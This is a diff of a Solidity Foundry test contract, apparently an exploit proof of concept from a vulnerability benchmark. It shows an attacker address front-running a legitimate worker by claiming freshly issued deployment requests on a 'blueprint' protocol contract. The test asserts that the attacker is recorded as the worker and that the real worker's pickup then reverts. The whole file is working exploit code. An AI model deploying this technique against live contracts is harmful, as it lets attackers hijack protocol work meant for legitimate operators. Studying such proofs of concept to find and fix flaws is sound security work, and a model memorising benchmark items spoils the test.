@@ -3,39 +3,56 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_446_L10_r1 is ExhibitHarness {
-    function _newReq(bytes32 pid) private returns (bytes32 req) {
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server");
-    }
-
     function exploit() internal override {
+        address victim = vm.addr(0xB0B);
+        address attacker = vm.addr(0xBAD);
+        address worker = vm.addr(0x1234);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        address attacker1 = address(0xA11CE1);
-        address attacker2 = address(0xA11CE2);
-        _attacker(attacker1);
-        _attacker(attacker2);
+        blueprint.addPaymentAddress(address(mockToken));
 
-        address legitWorker = workerAddress;
+        bytes32 pid1 = bytes32(uint256(0x1001));
+        bytes32 pid2 = bytes32(uint256(0x1002));
+        bytes32 req1 = _createIssuedRequest(victim, pid1, "proposal-one");
+        bytes32 req2 = _createIssuedRequest(victim, pid2, "proposal-two");
 
-        // Probe BEFORE: legitimate worker picks up a fresh issued request
-        bytes32 pid1 = keccak256("proj-1");
-        bytes32 req1 = _newReq(pid1);
-        bytes memory data1 = abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pid1, req1));
-        vm.prank(legitWorker);
-        bool okBefore = _probe("workerPickup", address(blueprint), data1);
-        assertTrue(okBefore, "legit worker could not pick up before attack");
+        vm.startPrank(worker);
+        bool okBefore = _probe(
+            "worker_pickup",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
+        );
+        vm.stopPrank();
+        assertTrue(okBefore, "legit pickup before attack failed");
 
-        // Attack: attacker EOA picks up a fresh issued request first
-        bytes32 pid2 = keccak256("proj-2");
-        bytes32 req2 = _newReq(pid2);
-        vm.prank(attacker1);
+        vm.startPrank(attacker);
         blueprint.submitDeploymentRequest(pid2, req2);
+        vm.stopPrank();
 
-        // Probe AFTER: legitimate worker tries to pick up the fresh request2
-        bytes memory data2 = abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pid2, req2));
-        vm.prank(legitWorker);
-        bool okAfter = _probe("workerPickup", address(blueprint), data2);
-        assertFalse(okAfter, "legit worker should be blocked after attacker pickup");
+        (, address pickedBy) = blueprint.requestDeploymentStatus(req2);
+        assertEq(pickedBy, attacker, "attacker not recorded as worker");
+
+        vm.startPrank(worker);
+        bool okAfter = _probe(
+            "worker_pickup",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
+        );
+        vm.stopPrank();
+        assertFalse(okAfter, "legit pickup after attack should revert");
+    }
+
+    function _createIssuedRequest(address user, bytes32 pid, string memory proposal)
+        private
+        returns (bytes32 requestID)
+    {
+        vm.startPrank(user);
+        requestID = blueprint.createAgentWithToken(pid, proposal, address(0), "server", address(mockToken));
+        vm.stopPrank();
     }
 }
